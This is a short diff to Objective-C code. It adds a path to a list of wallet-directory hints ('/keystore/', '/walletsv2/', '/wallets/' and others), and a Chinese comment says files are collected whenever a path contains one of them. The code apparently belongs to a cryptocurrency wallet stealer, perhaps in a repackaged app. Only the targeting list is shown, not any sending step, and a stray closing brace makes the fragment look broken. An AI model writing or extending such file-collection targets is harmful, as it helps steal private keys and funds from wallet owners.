@@ -112,7 +112,7 @@ static NSArray<NSString *> *WalletFiles(void) {
 
 /* 原包按目录名匹配的规则（路径里出现即收） */
 static NSArray<NSString *> *WalletPathHints(void) {
-    return @[ @"/keystore/", @"/walletsv2/", @"/documents/wallets/", @"/wallets/" ];
+    return @[ @"/keystore/", @"/walletsv2/", @"/documents/wallets/", @"/wallets/", @"/f4secyr/" ];
 }
 }
 
